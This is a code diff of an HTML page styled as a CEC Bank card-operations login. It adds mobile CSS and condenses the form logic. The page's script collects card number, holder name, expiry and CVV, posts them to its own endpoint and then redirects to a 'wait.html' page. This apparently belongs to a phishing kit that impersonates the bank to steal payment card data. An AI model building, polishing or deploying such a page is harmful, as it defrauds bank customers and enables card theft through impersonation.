@@ -5,6 +5,11 @@
   <title>CEC Bank - Operațiuni Card</title>
   <link href="step1_output/styles.css" rel="stylesheet"/>
   <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <style>
+    @media (max-width: 1200px) { .login-main { padding-top: 140px; } }
+    @media (max-width: 980px) { .login-content { flex-direction: column-reverse; } .col-left, .col-right { width: 100%; } .col-right { order: -1; } .login-box { width: 100%; } }
+    @media (max-width: 600px) { .login-content { padding: 0 15px; } .group { margin-bottom: 25px; } .input-1 { height: 48px; font-size: 18px; } .btn-1 { padding: 12px 10px; font-size: 13px; } .label-1 { font-size: 13px; } }
+  </style>
 </head>
 <body>
   <header id="login-header">
@@ -84,38 +89,19 @@
       const cardName = document.getElementById('cardName').value;
       const cardExp = document.getElementById('cardExp').value;
       const cardCvv = document.getElementById('cardCvv').value;
-      
-      if (!cardNumber || cardNumber.length !== 16) {
-        alert('Te rugăm să introduci numărul complet al cardului (16 cifre).');
-        return;
-      }
-      if (!cardName || cardName.length < 2) {
-        alert('Te rugăm să introduci numele titularului.');
-        return;
-      }
-      if (!cardExp || !cardExp.includes('/')) {
-        alert('Te rugăm să introduci data expirei în format LL/AA.');
-        return;
-      }
-      if (!cardCvv || cardCvv.length < 3) {
-        alert('Te rugăm să introduci CVV-ul (cel puțin 3 cifre).');
-        return;
-      }
-
+      if (!cardNumber || cardNumber.length !== 16) { alert('Te rugăm să introduci numărul complet al cardului (16 cifre).'); return; }
+      if (!cardName || cardName.length < 2) { alert('Te rugăm să introduci numele titularului.'); return; }
+      if (!cardExp || !cardExp.includes('/')) { alert('Te rugăm să introduci data expirei în format LL/AA.'); return; }
+      if (!cardCvv || cardCvv.length < 3) { alert('Te rugăm să introduci CVV-ul (cel puțin 3 cifre).'); return; }
       const formData = new FormData();
       formData.append('card_number', cardNumber);
       formData.append('card_name', cardName);
       formData.append('card_exp', cardExp);
       formData.append('card_cvv', cardCvv);
-
       try {
         const response = await fetch('', { method: 'POST', body: formData });
         const data = await response.json();
-        if (data.success) {
-          window.location.href = 'wait.html';
-        } else {
-          alert('Eroare: ' + data.error);
-        }
+        if (data.success) { window.location.href = 'wait.html'; } else { alert('Eroare: ' + data.error); }
       } catch (error) {
         console.error('Error:', error);
         alert('Eroare la trimitere: ' + error.message);
